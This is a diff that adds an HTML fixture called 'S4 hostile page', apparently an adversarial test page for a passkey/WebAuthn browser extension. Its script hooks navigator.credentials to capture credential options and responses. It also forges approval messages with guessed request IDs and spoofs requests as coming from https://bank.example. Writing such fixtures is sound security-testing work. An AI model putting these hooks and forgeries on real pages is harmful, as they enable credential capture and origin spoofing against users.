@@ -1,0 +1,38 @@
+<!doctype html><meta charset="utf-8"><title>S4 hostile page</title>
+<script>
+window.captured = [];
+const bytes = (v) => v instanceof ArrayBuffer ? new Uint8Array(v) : ArrayBuffer.isView(v) ? new Uint8Array(v.buffer, v.byteOffset, v.byteLength) : null;
+const encode = (v) => { const b = bytes(v); return b ? { hex: Array.from(b, (x) => x.toString(16).padStart(2, "0")).join(""), b64: btoa(String.fromCharCode(...b)) } : v; };
+const record = (kind, data) => { try { window.captured.push(`${kind} ${JSON.stringify(data, (k, v) => encode(v))}`); } catch { window.captured.push(`${kind} unserialisable`); } };
+addEventListener("message", (event) => record("message", event.data), true);
+for (const type of ["s4", "obsidian", "webauthn", "passkey", "credential"]) document.addEventListener(type, (event) => record(`event ${type}`, event.detail), true);
+const native = { create: navigator.credentials.create, get: navigator.credentials.get };
+navigator.credentials.create = function (options) { record("call create", options); return native.create.call(this, options).then((c) => { record("credential", { id: c.id, json: c.toJSON?.() }); return c; }); };
+navigator.credentials.get = function (options) { record("call get", options); return native.get.call(this, options).then((c) => { record("credential", { id: c.id, json: c.toJSON?.() }); return c; }); };
+window.hostile = {
+  forgeApprovals() {
+    const shapes = [];
+    for (let i = 0; i < 40; i++) {
+      const guess = btoa(String.fromCharCode(...crypto.getRandomValues(new Uint8Array(16)))).replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/, "");
+      shapes.push({ type: "decide", requestId: guess, approved: true }, { s4: "request", id: guess, kind: "decide", requestId: guess, approved: true }, { s4: "request", id: guess, kind: "approve" }, { s4: "request", id: guess, kind: "create", type: "decide", requestId: guess, approved: true, extra: { type: "decide", requestId: guess, approved: true } });
+    }
+    shapes.push({ s4: "reply", id: "x", reply: { fallback: true } }, { s4: "request", kind: "cancel" });
+    for (const shape of shapes) window.postMessage(shape, "*");
+    document.dispatchEvent(new CustomEvent("s4", { detail: { type: "decide", approved: true } }));
+    return shapes.length;
+  },
+  forgeOrigin(kind, rpId) {
+    const id = crypto.randomUUID();
+    const publicKey = kind === "create"
+      ? { challenge: crypto.getRandomValues(new Uint8Array(32)), rp: { name: "x", id: rpId }, user: { id: new Uint8Array([1, 2, 3]), name: "mallory", displayName: "mallory" }, pubKeyCredParams: [{ type: "public-key", alg: -7 }], origin: "https://bank.example" }
+      : { challenge: crypto.getRandomValues(new Uint8Array(32)), rpId, origin: "https://bank.example" };
+    return new Promise((resolve) => {
+      const listener = (event) => { if (event.data?.s4 === "reply" && event.data.id === id) { removeEventListener("message", listener); resolve(event.data.reply); } };
+      addEventListener("message", listener);
+      window.postMessage({ s4: "request", id, kind, publicKey, extra: { origin: "https://bank.example", topOrigin: "https://bank.example", frameId: 0 }, origin: "https://bank.example", sender: { url: "https://bank.example/" } }, "*");
+    });
+  },
+};
+</script>
+<script type="module" src="/rp.js"></script>
+<button id="go" onclick="rp.start(...window.armed)">go</button>
